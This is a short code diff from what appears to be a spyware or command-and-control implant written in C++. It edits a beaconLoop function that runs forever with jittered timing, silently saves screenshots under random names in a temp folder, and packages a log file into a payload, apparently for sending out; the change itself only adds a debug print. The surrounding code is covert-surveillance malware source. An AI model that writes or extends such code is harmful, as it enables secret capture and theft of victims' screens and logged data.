@@ -144,7 +144,6 @@ void beaconLoop(std::string logPath) {
         return;
     }
 
-
     while (true) {
         std::cout << "beaconLoop() reached" << std::endl;
         int jitter = 100 + rand() % 50; // 10 - 15 seconds jitter
@@ -155,8 +154,9 @@ void beaconLoop(std::string logPath) {
 
         std::wstring randomFilename = genRandomFilename();
         std::wstring screenshotPath = tempPath + randomFilename;
-
+        
         SaveScreenToPNG(screenshotPath.data());
+        std::wcout << "Successfully saved screenshot to: " << screenshotPath << std::endl;
 
         std::string payloadToSend = txt2json(logPath);
         /*
